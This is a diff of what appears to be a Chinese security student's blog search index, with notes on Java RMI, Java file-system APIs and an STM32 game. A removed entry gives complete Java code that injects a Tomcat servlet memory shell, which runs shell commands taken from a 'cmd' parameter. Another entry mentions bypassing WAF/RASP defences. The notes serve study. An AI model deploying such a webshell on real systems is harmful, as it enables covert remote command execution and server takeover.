+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> java.rmi.Naming;</span><br><span class="line"><span class="keyword">import</span> java.rmi.registry.LocateRegistry;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">RMIServer</span> &#123;</span><br><span class="line">    <span class="keyword">private</span> <span class="keyword">void</span> <span class="title function_">start</span><span class="params">()</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line">        <span class="type">RemoteHelloWorld</span> <span class="variable">helloWorld</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">RemoteHelloWorldImpl</span>();</span><br><span class="line">        LocateRegistry.createRegistry(<span class="number">1099</span>);</span><br><span class="line">        Naming.bind(<span class="string">&quot;rmi://49.235.169.119:3333/Hello&quot;</span>, helloWorld);</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line">        <span class="keyword">new</span> <span class="title class_">RMIServer</span>().start();</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<p>RMIClient使用<code>Naming.lookup</code>在Registry中找到HelloWorld的对象，这里也可以看出来接口的重要性: 虽然我们是在远程调用方法，但是我们还是需要实例知道有哪些方法，因此客户端也需要这个接口。</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> java.rmi.Naming;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">RMIClient</span> &#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception&#123;</span><br><span class="line">        <span class="type">RemoteHelloWorld</span> <span class="variable">helloWorld</span> <span class="operator">=</span> (RemoteHelloWorld) Naming.lookup(<span class="string">&quot;rmi://49.235.169.119:3333/Hello&quot;</span>);</span><br><span class="line">        <span class="type">String</span> <span class="variable">ret</span> <span class="operator">=</span> helloWorld.hello();</span><br><span class="line">        System.out.println(ret);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<h2 id="过程"><a href="#过程" class="headerlink" title="过程"></a>过程</h2><p>客户端绑定一个Registry，并向里面请求hello的方法，然后Registry返回一个序列化后的hello的方法的对象，客户端反序列化该对象，发现该对象是一个远程对象，于是再与这个地址建立TCP连接 ，实现远程方法调用</p>
+<blockquote>
+<p>Registry是管理远程对象的地方，可以理解为一个后台，但是我们无法直接通过客户端调用”后台”的接口， </p>
+</blockquote>
+]]></content>
+      <categories>
+        <category>网络安全</category>
+      </categories>
+      <tags>
+        <tag>RMI</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>django·blog</title>
     <url>/2025/07/11/sinead%C2%B7django%C2%B7blog/</url>
     <content><![CDATA[<h1 id="django·blog（附源码）"><a href="#django·blog（附源码）" class="headerlink" title="django·blog（附源码）"></a>django·blog（附源码）</h1><p>登陆</p>
@@ -738,28 +714,6 @@
       </categories>
       <tags>
         <tag>django·blog</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>stm32_88点阵式_俄罗斯方块</title>
-    <url>/2025/07/11/stm32_88%E7%82%B9%E9%98%B5%E5%BC%8F_%E4%BF%84%E7%BD%97%E6%96%AF%E6%96%B9%E5%9D%97/</url>
-    <content><![CDATA[<h1 id="stm32-88点阵式-俄罗斯方块（附源码）"><a href="#stm32-88点阵式-俄罗斯方块（附源码）" class="headerlink" title="stm32_88点阵式_俄罗斯方块（附源码）"></a>stm32_88点阵式_俄罗斯方块（附源码）</h1><p>用的b站江科大套件</p>
-<p>这个点阵式焊反了，需要自己改</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015945.png"></p>
-<p>整体</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015916.png"></p>
-<p>游戏时：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018733.png"></p>
-<p>游戏结束会滚动显示end 和游戏分数</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018347.png"></p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112019650.png"></p>
-<p>项目地址：<br><a href="https://github.com/hanggerui88/stm32_game">https://github.com/hanggerui88/stm32_game</a></p>
-]]></content>
-      <categories>
-        <category>课设</category>
-      </categories>
-      <tags>
-        <tag>stm32_88点阵式_俄罗斯方块</tag>
       </tags>
   </entry>
   <entry>
@@ -921,36 +875,25 @@
       </tags>
   </entry>
   <entry>
-    <title>习思想</title>
-    <url>/2025/10/05/%E4%B9%A0%E6%80%9D%E6%83%B3/</url>
-    <content><![CDATA[<h1 id="习思想"><a href="#习思想" class="headerlink" title="习思想"></a>习思想</h1><p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510052124899.png"></p>
-<blockquote>
-<p>差不多就做到这吧，还有二十大部分没有细看，还有一些细节没有补充🐫</p>
-</blockquote>
-]]></content>
-      <categories>
-        <category>考公</category>
-      </categories>
-      <tags>
-        <tag>习思想</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>住宿登记辅助系统</title>
-    <url>/2025/07/11/%E4%BD%8F%E5%AE%BF%E7%99%BB%E8%AE%B0%E8%BE%85%E5%8A%A9%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<h1 id="住宿登记辅助系统-（附源码）"><a href="#住宿登记辅助系统-（附源码）" class="headerlink" title="住宿登记辅助系统 （附源码）"></a>住宿登记辅助系统 （附源码）</h1><p>设计了触发器，动态获得未来14天的房间状态以及房价，</p>
-<p>用的idea，java mvc框架详情看项目</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112027910.png"></p>
-<p>可以根据类型，标签，日期进行搜索</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112029445.png"></p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112031418.png"></p>
-<p>项目地址：<a href="https://github.com/hanggerui88/hotel">https://github.com/hanggerui88/hotel</a></p>
+    <title>stm32_88点阵式_俄罗斯方块</title>
+    <url>/2025/07/11/stm32_88%E7%82%B9%E9%98%B5%E5%BC%8F_%E4%BF%84%E7%BD%97%E6%96%AF%E6%96%B9%E5%9D%97/</url>
+    <content><![CDATA[<h1 id="stm32-88点阵式-俄罗斯方块（附源码）"><a href="#stm32-88点阵式-俄罗斯方块（附源码）" class="headerlink" title="stm32_88点阵式_俄罗斯方块（附源码）"></a>stm32_88点阵式_俄罗斯方块（附源码）</h1><p>用的b站江科大套件</p>
+<p>这个点阵式焊反了，需要自己改</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015945.png"></p>
+<p>整体</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015916.png"></p>
+<p>游戏时：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018733.png"></p>
+<p>游戏结束会滚动显示end 和游戏分数</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018347.png"></p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112019650.png"></p>
+<p>项目地址：<br><a href="https://github.com/hanggerui88/stm32_game">https://github.com/hanggerui88/stm32_game</a></p>
 ]]></content>
       <categories>
         <category>课设</category>
       </categories>
       <tags>
-        <tag>java</tag>
+        <tag>stm32_88点阵式_俄罗斯方块</tag>
       </tags>
   </entry>
   <entry>
@@ -966,57 +909,27 @@
       </tags>
   </entry>
   <entry>
-    <title>内存马学习笔记（二）</title>
-    <url>/2024/03/17/%E5%86%85%E5%AD%98%E9%A9%AC%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0%EF%BC%88%E4%BA%8C%EF%BC%89/</url>
-    <content><![CDATA[<h1 id="内存马学习笔记（二）"><a href="#内存马学习笔记（二）" class="headerlink" title="内存马学习笔记（二）"></a>内存马学习笔记（二）</h1><h2 id="severlet内存马"><a href="#severlet内存马" class="headerlink" title="severlet内存马"></a>severlet内存马</h2><p>还是那两句话</p>
-<p> Servlet、Listener、Filter 由 <code>javax.servlet.ServletContext</code> 去加载 </p>
-<p> Servlet 3.0 API 允许使 ServletContext 用动态进行注册 </p>
-<h3 id="先分析流程"><a href="#先分析流程" class="headerlink" title="先分析流程"></a>先分析流程</h3><p>createstandard  context&#x3D;StandardEngine[Catalina].StandardHost[localhost].StandardContext[&#x2F;tomcat_war]</p>
-<blockquote>
-<p>catalina 就是Tomcat服务器使用的 Apache实现的servlet容器的 名字。</p>
-<p>Tomcat的核心分为3个部分: </p>
-<p>（1）Web容器—处理静态页面； （2）catalina — 一个servlet容器—–处理servlet; （3）还有就是JSP容器，它就是把jsp页面翻译成一般的servlet。</p>
-</blockquote>
-<blockquote>
-<p>对于tomcat的目录来说，<code>webapps目录</code>对应的就是 <code>Host</code> 组件，下面的 <code>cas</code> 和 <code>manager</code> 等一个个webapp对应的就是 <code>Context</code> 组件，Wrapper 就是容器内的 Servlet了</p>
-</blockquote>
-<p>接着根据hostconfig类manageapp方法，通过 addchild，把Wrapper 装载到severlet</p>
-<p>然后就是child.start(),然后一系列filter就进入了service方法</p>
-<blockquote>
-<p>在servelet装载前  org.apache.catalina.core.StandardContext#startInternal()中表明了Tomcat启动加载的顺序：Listener -&gt; Filter -&gt; Servlet </p>
-<p>同时也要注意这里的<code> loadOnStartup</code>,对于他我们需要满足一些条件</p>
-</blockquote>
-<h3 id="写exp"><a href="#写exp" class="headerlink" title="写exp"></a>写exp</h3><p>先创立一个恶意的servlet</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="type">Servlet</span> <span class="variable">servlet</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Servlet</span>() &#123;</span><br><span class="line">            <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">init</span><span class="params">(ServletConfig config)</span> <span class="keyword">throws</span> ServletException &#123;</span><br><span class="line"></span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> ServletConfig <span class="title function_">getServletConfig</span><span class="params">()</span> &#123;</span><br><span class="line">                <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">service</span><span class="params">(ServletRequest req, ServletResponse res)</span> <span class="keyword">throws</span> ServletException, IOException &#123;</span><br><span class="line">                <span class="type">String</span> <span class="variable">cmd</span> <span class="operator">=</span> req.getParameter(<span class="string">&quot;cmd&quot;</span>);</span><br><span class="line">                <span class="type">boolean</span> isLinux=<span class="literal">true</span>;</span><br><span class="line">                <span class="type">String</span> <span class="variable">property</span> <span class="operator">=</span> System.getProperty(<span class="string">&quot;os.name&quot;</span>);</span><br><span class="line">                <span class="comment">//获取当前操作系统的名字，property财产，所有物</span></span><br><span class="line">                <span class="keyword">if</span>(property!=<span class="literal">null</span>&amp;&amp;property.toLowerCase().contains(<span class="string">&quot;win&quot;</span>))&#123;</span><br><span class="line">                    isLinux=<span class="literal">false</span>;</span><br><span class="line">                &#125;</span><br><span class="line">                String[] cmds = isLinux ? <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;bin/sh&quot;</span>, <span class="string">&quot;-c&quot;</span>, cmd&#125; : <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;cmd.exe&quot;</span>, <span class="string">&quot;/c&quot;</span>, cmd&#125;;</span><br><span class="line">                <span class="comment">//利用“bin/sh”下的解释器，参数是 -c，表示后面的参数将已命名执行，执行的命令是ps -ef | grep java，查看所有进程，利用管道符把结果传给右边</span></span><br><span class="line">                <span class="type">InputStream</span> <span class="variable">inputStream</span> <span class="operator">=</span> Runtime.getRuntime().exec(cmds).getInputStream();</span><br><span class="line">                <span class="comment">//getinputstream()用来读取输出结果</span></span><br><span class="line">                <span class="type">Scanner</span> <span class="variable">scanner</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Scanner</span>(inputStream).useDelimiter(<span class="string">&quot;\\a&quot;</span>);</span><br><span class="line">                <span class="type">String</span> <span class="variable">s</span> <span class="operator">=</span> scanner.hasNext() ? scanner.next() : <span class="string">&quot;&quot;</span>;</span><br><span class="line">                <span class="type">PrintWriter</span> <span class="variable">writer</span> <span class="operator">=</span> res.getWriter();</span><br><span class="line">                writer.println(s);</span><br><span class="line">                writer.flush();</span><br><span class="line">                writer.close();</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> String <span class="title function_">getServletInfo</span><span class="params">()</span> &#123;</span><br><span class="line">                <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">destroy</span><span class="params">()</span> &#123;</span><br><span class="line"></span><br><span class="line">            &#125;</span><br><span class="line">        &#125;;</span><br></pre></td></tr></table></figure>
+    <title>JAVA文件系统</title>
+    <url>/2024/04/22/JAVA%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F/</url>
+    <content><![CDATA[<h1 id="JAVA文件系统"><a href="#JAVA文件系统" class="headerlink" title="JAVA文件系统"></a>JAVA文件系统</h1><p>JAVA SE内置了两类文件系统:：<code>java.io</code>和<code>java.nio</code>，<code>java.nio</code>的实现是<code>sun.nio</code></p>
+<p><img src="D:%5C%E6%96%87%E6%A1%A3%5Cctf%5C%E5%9B%BE%E7%89%87%5C20210707110121.png"></p>
+<h2 id="JAVA-IO-文件系统"><a href="#JAVA-IO-文件系统" class="headerlink" title="JAVA IO 文件系统"></a>JAVA IO 文件系统</h2><p>Java抽象出了一个文件系统的对象:<code>java.io.FileSystem</code>，不同的操作系统有不一样的文件系统,例如<code>Windows</code>和<code>Unix</code>就是两种不一样的文件系统： <code>java.io.UnixFileSystem</code>、<code>java.io.WinNTFileSystem</code><br><img src="https://tuchuang-1300339532.cos.ap-chengdu.myqcloud.com/img/20210707110434.png" alt="img"><br><code>java.io.FileSystem</code>是一个抽象类，它抽象了对文件的操作，不同操作系统版本的JDK会实现其抽象的方法从而也就实现了跨平台的文件的访问操作。</p>
+<p>需要注意的点有：<br>\1. 并不是所有的文件操作都在<code>java.io.FileSystem</code>中定义,文件的读取最终调用的是<code>java.io.FileInputStream#read0、readBytes</code>、<code>java.io.RandomAccessFile#read0、readBytes</code>,而写文件调用的是<code>java.io.FileOutputStream#writeBytes</code>、<code>java.io.RandomAccessFile#write0</code>。<br>\2. Java有两类文件系统API！一个是基于<code>阻塞模式的IO</code>的文件系统，另一是JDK7+基于<code>NIO.2</code>的文件系统。</p>
+<h3 id="FileInputStream"><a href="#FileInputStream" class="headerlink" title="FileInputStream#"></a>FileInputStream<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/JavaWeb%E5%AE%89%E5%85%A8-%E6%96%87%E7%AB%A0%E5%A4%8D%E7%8E%B0/JAVA%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F/#fileinputstream">#</a></h3><p>示例代码如下。</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">package</span> top.longlone;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.io.ByteArrayOutputStream;</span><br><span class="line"><span class="keyword">import</span> java.io.File;</span><br><span class="line"><span class="keyword">import</span> java.io.FileInputStream;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">FileStudy</span> &#123;</span><br><span class="line"><span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line"><span class="type">File</span> <span class="variable">file</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">File</span>(<span class="string">&quot;C:\Users\11624\Desktop\test.txt&quot;</span>);</span><br><span class="line"><span class="type">FileInputStream</span> <span class="variable">fileInputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">FileInputStream</span>(file);</span><br><span class="line"><span class="type">int</span> <span class="variable">a</span> <span class="operator">=</span> <span class="number">0</span>;</span><br><span class="line"><span class="type">byte</span>[] bytes = <span class="keyword">new</span> <span class="title class_">byte</span>[<span class="number">1024</span>];</span><br><span class="line"><span class="type">ByteArrayOutputStream</span> <span class="variable">byteArrayOutputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">ByteArrayOutputStream</span>();</span><br><span class="line"><span class="keyword">while</span> ((a = fileInputStream.read(bytes)) != -<span class="number">1</span>) &#123;java</span><br><span class="line">byteArrayOutputStream.write(bytes, <span class="number">0</span>, a);</span><br><span class="line">&#125;</span><br><span class="line">System.out.println(byteArrayOutputStream.toString());</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
 
-<p>servletcontext#addservlet被ApplicationContextFacade调用，根本是在ApplicationContext类实现</p>
-<blockquote>
-<p>addservlet:</p>
-<p>根据servletName获取wrapper，（这里的createwrapper是调用的standardcontext里的方法）通过addchild添加到context里面，并添加一些信息，返回ApplicationServletRegistration</p>
-</blockquote>
-<p>可以通过如下代码实现：</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="type">StandardContext</span> <span class="variable">servletContext</span> <span class="operator">=</span> (StandardContext)req.getSession().getServletContext();</span><br><span class="line">     <span class="type">Wrapper</span> <span class="variable">mywrapper</span> <span class="operator">=</span> servletContext.createWrapper();</span><br><span class="line">     mywrapper.setName(<span class="string">&quot;mywapper&quot;</span>);</span><br><span class="line">     mywrapper.setServletClass(servletContext.getClass().getName());</span><br><span class="line">     mywrapper.setLoadOnStartup(<span class="number">1</span>);</span><br><span class="line">     <span class="comment">// 设置为1才会将Servlet添加至容器</span></span><br><span class="line">     <span class="comment">// 当值为0或者大于0时，表示容器在应用启动时就加载这个servlet；读取 web.xml中的每个Servlet 或者新建Servlet 默认是 -1</span></span><br><span class="line">     mywrapper.setServlet((Servlet) servletContext);</span><br></pre></td></tr></table></figure>
+<h3 id="FileOutputStream"><a href="#FileOutputStream" class="headerlink" title="FileOutputStream"></a>FileOutputStream</h3><p>示例代码如下。</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line"><span class="keyword">package</span> top.longlone;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.io.File;</span><br><span class="line"><span class="keyword">import</span> java.io.FileOutputStream;</span><br><span class="line"><span class="keyword">import</span> java.nio.charset.StandardCharsets;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">FileStudy</span> &#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line">        <span class="type">File</span> <span class="variable">file</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">File</span>(<span class="string">&quot;C:\\Users\\11624\\Desktop\\test2.txt&quot;</span>);</span><br><span class="line">        <span class="type">String</span> <span class="variable">content</span> <span class="operator">=</span> <span class="string">&quot;Hello world.&quot;</span>;</span><br><span class="line">        <span class="type">FileOutputStream</span> <span class="variable">fileOutputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">FileOutputStream</span>(file);</span><br><span class="line">        fileOutputStream.write(content.getBytes(StandardCharsets.UTF_8));</span><br><span class="line">        fileOutputStream.flush();</span><br><span class="line">        fileOutputStream.close();</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
-<blockquote>
-<p>正常时wrapper装载到context,而我们是把当前context装载到<font color='red'>mywrapper</font></p>
-</blockquote>
-<p>但是现在的wrapper并不在  StandardContext 的 children 里面，可以通过 <code>StandardContext#addChild</code> 把它加到 StandardContext 的 children 当中。</p>
-<blockquote>
-<p>addchild中除了把wrapper添加进去,还进行了遍历,添加<code>servletMappings</code></p>
-</blockquote>
-<p>可以通过如下代码实现:</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line">servletContext.addChild(myWrapper);</span><br><span class="line">servletContext.addServletMapping(<span class="string">&quot;/testservlet&quot;</span>,<span class="string">&quot;mywapper&quot;</span>);</span><br></pre></td></tr></table></figure>
 
-<p>最终版本:</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> org.apache.catalina.Wrapper;</span><br><span class="line"><span class="keyword">import</span> org.apache.catalina.core.ApplicationContext;</span><br><span class="line"><span class="keyword">import</span> org.apache.catalina.core.StandardContext;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.*;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.annotation.WebServlet;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.http.HttpServlet;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.http.HttpServletRequest;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.http.HttpServletResponse;</span><br><span class="line"><span class="keyword">import</span> java.io.IOException;</span><br><span class="line"><span class="keyword">import</span> java.io.InputStream;</span><br><span class="line"><span class="keyword">import</span> java.io.PrintWriter;</span><br><span class="line"><span class="keyword">import</span> java.lang.reflect.Field;</span><br><span class="line"><span class="keyword">import</span> java.util.Scanner;</span><br><span class="line"></span><br><span class="line"><span class="meta">@WebServlet(&quot;/*&quot;)</span></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">evilservlet</span> <span class="keyword">extends</span> <span class="title class_">HttpServlet</span> &#123;</span><br><span class="line">    <span class="meta">@Override</span></span><br><span class="line">    <span class="keyword">protected</span> <span class="keyword">void</span> <span class="title function_">doGet</span><span class="params">(HttpServletRequest req, HttpServletResponse resp)</span> <span class="keyword">throws</span> ServletException, IOException &#123;</span><br><span class="line">        <span class="keyword">try</span>&#123;</span><br><span class="line">            <span class="type">String</span> <span class="variable">urlPattern</span> <span class="operator">=</span> <span class="string">&quot;/hello&quot;</span>;</span><br><span class="line">            <span class="comment">//String urlPattern = &quot;*&quot;;</span></span><br><span class="line">            <span class="type">String</span> <span class="variable">servletName</span> <span class="operator">=</span> <span class="string">&quot;hello&quot;</span>;</span><br><span class="line">            <span class="comment">// 从 request 中获取 servletContext</span></span><br><span class="line">            <span class="type">ServletContext</span> <span class="variable">servletContext</span> <span class="operator">=</span> req.getSession().getServletContext();</span><br><span class="line">            <span class="comment">// 如果已有此 servletName 的 Servlet，则不再重复添加</span></span><br><span class="line">            <span class="keyword">if</span>(servletContext.getServletRegistration(servletName) == <span class="literal">null</span>) &#123;</span><br><span class="line">                <span class="type">Field</span> <span class="variable">servletfield</span> <span class="operator">=</span> servletContext.getClass().getDeclaredField(<span class="string">&quot;context&quot;</span>);</span><br><span class="line">                servletfield.setAccessible(<span class="literal">true</span>);</span><br><span class="line">                <span class="type">ApplicationContext</span> <span class="variable">applicationContext</span> <span class="operator">=</span> (ApplicationContext) servletfield.get(servletContext);</span><br><span class="line"></span><br><span class="line">                <span class="type">Field</span> <span class="variable">contextfield</span> <span class="operator">=</span> applicationContext.getClass().getDeclaredField(<span class="string">&quot;context&quot;</span>);</span><br><span class="line">                contextfield.setAccessible(<span class="literal">true</span>);</span><br><span class="line">                <span class="type">StandardContext</span> <span class="variable">standardContext</span> <span class="operator">=</span> (StandardContext) contextfield.get(applicationContext);</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">                <span class="comment">//新建servlet</span></span><br><span class="line">                <span class="type">Servlet</span> <span class="variable">servlet</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Servlet</span>() &#123;</span><br><span class="line">                    <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">init</span><span class="params">(ServletConfig servletConfig)</span> <span class="keyword">throws</span> ServletException &#123;</span><br><span class="line"></span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> ServletConfig <span class="title function_">getServletConfig</span><span class="params">()</span> &#123;</span><br><span class="line">                        <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">service</span><span class="params">(ServletRequest servletRequest, ServletResponse servletResponse)</span> <span class="keyword">throws</span> ServletException, IOException &#123;</span><br><span class="line">                        <span class="type">String</span> <span class="variable">cmd</span> <span class="operator">=</span> servletRequest.getParameter(<span class="string">&quot;cmd&quot;</span>);</span><br><span class="line">                        <span class="type">boolean</span> <span class="variable">isLinux</span> <span class="operator">=</span> <span class="literal">true</span>;</span><br><span class="line">                        <span class="type">String</span> <span class="variable">osTyp</span> <span class="operator">=</span> System.getProperty(<span class="string">&quot;os.name&quot;</span>);</span><br><span class="line">                        <span class="keyword">if</span> (osTyp != <span class="literal">null</span> &amp;&amp; osTyp.toLowerCase().contains(<span class="string">&quot;win&quot;</span>)) &#123;</span><br><span class="line">                            isLinux = <span class="literal">false</span>;</span><br><span class="line">                        &#125;</span><br><span class="line">                        String[] cmds = isLinux ? <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;sh&quot;</span>, <span class="string">&quot;-c&quot;</span>, cmd&#125; : <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;cmd.exe&quot;</span>, <span class="string">&quot;/c&quot;</span>, cmd&#125;;</span><br><span class="line">                        <span class="type">InputStream</span> <span class="variable">in</span> <span class="operator">=</span> Runtime.getRuntime().exec(cmds).getInputStream();</span><br><span class="line">                        <span class="type">Scanner</span> <span class="variable">s</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Scanner</span>(in).useDelimiter(<span class="string">&quot;\\a&quot;</span>);</span><br><span class="line">                        <span class="type">String</span> <span class="variable">output</span> <span class="operator">=</span> s.hasNext() ? s.next() : <span class="string">&quot;&quot;</span>;</span><br><span class="line">                        <span class="type">PrintWriter</span> <span class="variable">out</span> <span class="operator">=</span> servletResponse.getWriter();</span><br><span class="line">                        out.println(output);</span><br><span class="line">                        out.flush();</span><br><span class="line">                        out.close();</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> String <span class="title function_">getServletInfo</span><span class="params">()</span> &#123;</span><br><span class="line">                        <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">destroy</span><span class="params">()</span> &#123;</span><br><span class="line"></span><br><span class="line">                    &#125;</span><br><span class="line">                &#125;;</span><br><span class="line"></span><br><span class="line">                <span class="comment">// 使用 Wrapper 封装 Servlet</span></span><br><span class="line">                <span class="type">Wrapper</span> <span class="variable">wrapper</span> <span class="operator">=</span> standardContext.createWrapper();</span><br><span class="line">                wrapper.setLoadOnStartup(<span class="number">1</span>);</span><br><span class="line">                wrapper.setName(servletName);</span><br><span class="line">                wrapper.setServlet(servlet);</span><br><span class="line">                wrapper.setServletClass(servlet.getClass().getName());</span><br><span class="line">                <span class="comment">// 向 children 中添加 wrapper</span></span><br><span class="line">                standardContext.addChild(wrapper);</span><br><span class="line">                <span class="comment">// 添加 servletMappings</span></span><br><span class="line">                standardContext.addServletMapping(urlPattern, servletName);</span><br><span class="line">                <span class="type">PrintWriter</span> <span class="variable">writer</span> <span class="operator">=</span> resp.getWriter();</span><br><span class="line">                writer.println(<span class="string">&quot;inject success !&quot;</span>);</span><br><span class="line">            &#125;</span><br><span class="line">        &#125;<span class="keyword">catch</span> (Exception e)&#123;</span><br><span class="line">            e.printStackTrace();</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
-<p><a href="https://www.jianshu.com/p/ed74f6e1cbdb">参考连接</a></p>
+<h2 id="JAVA-NIO-2-文件系统"><a href="#JAVA-NIO-2-文件系统" class="headerlink" title="JAVA NIO.2 文件系统#"></a>JAVA NIO.2 文件系统<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/JavaWeb%E5%AE%89%E5%85%A8-%E6%96%87%E7%AB%A0%E5%A4%8D%E7%8E%B0/JAVA%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F/#java-nio2-%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F">#</a></h2><p>Java 7提出了一个基于NIO的文件系统，这个NIO文件系统和阻塞IO文件系统两者是完全独立的。<code>java.nio.file.spi.FileSystemProvider</code>对文件的封装和<code>java.io.FileSystem</code>同理。<br>NIO的文件操作在不同的系统的最终实现类也是不一样的，比如Mac的实现类是: <code>sun.nio.fs.UnixNativeDispatcher</code>,而Windows的实现类是<code>sun.nio.fs.WindowsNativeDispatcher</code>。<br>合理的利用NIO文件系统这一特性我们可以绕过某些只是防御了<code>java.io.FileSystem</code>的<code>WAF</code>&#x2F;<code>RASP</code></p>
 ]]></content>
       <categories>
         <category>网络安全</category>
       </categories>
       <tags>
-        <tag>severlet内存马</tag>
+        <tag>JAVA文件系统</tag>
       </tags>
   </entry>
   <entry>
@@ -1152,22 +1065,86 @@
       </tags>
   </entry>
   <entry>
-    <title>党史</title>
-    <url>/2025/10/04/%E5%85%9A%E5%8F%B2/</url>
-    <content><![CDATA[<h1 id="党史"><a href="#党史" class="headerlink" title="党史"></a>党史</h1><blockquote>
